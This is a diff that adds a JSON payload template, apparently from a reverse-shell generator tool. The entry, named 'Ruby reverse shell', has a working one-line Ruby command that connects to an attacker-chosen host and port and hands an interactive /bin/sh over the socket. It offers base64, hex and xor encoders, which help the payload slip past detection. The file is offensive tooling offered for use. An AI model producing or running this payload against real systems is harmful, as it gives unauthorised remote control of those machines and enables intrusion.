@@ -1,0 +1,38 @@
+{
+  "id": "revshell.ruby",
+  "category": "revshell",
+  "name": "Ruby reverse shell",
+  "description": "TCPSocket + exec sprintf.",
+  "fields": [
+    {
+      "name": "lhost",
+      "type": "ip",
+      "label": "LHOST",
+      "default": "0.0.0.0"
+    },
+    {
+      "name": "lport",
+      "type": "port",
+      "label": "LPORT",
+      "default": "4444"
+    }
+  ],
+  "template": "ruby -rsocket -e 'f=TCPSocket.open(\"{{lhost}}\",{{lport}}).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor",
+    "uppercase",
+    "lowercase"
+  ],
+  "escapeContext": "shell",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
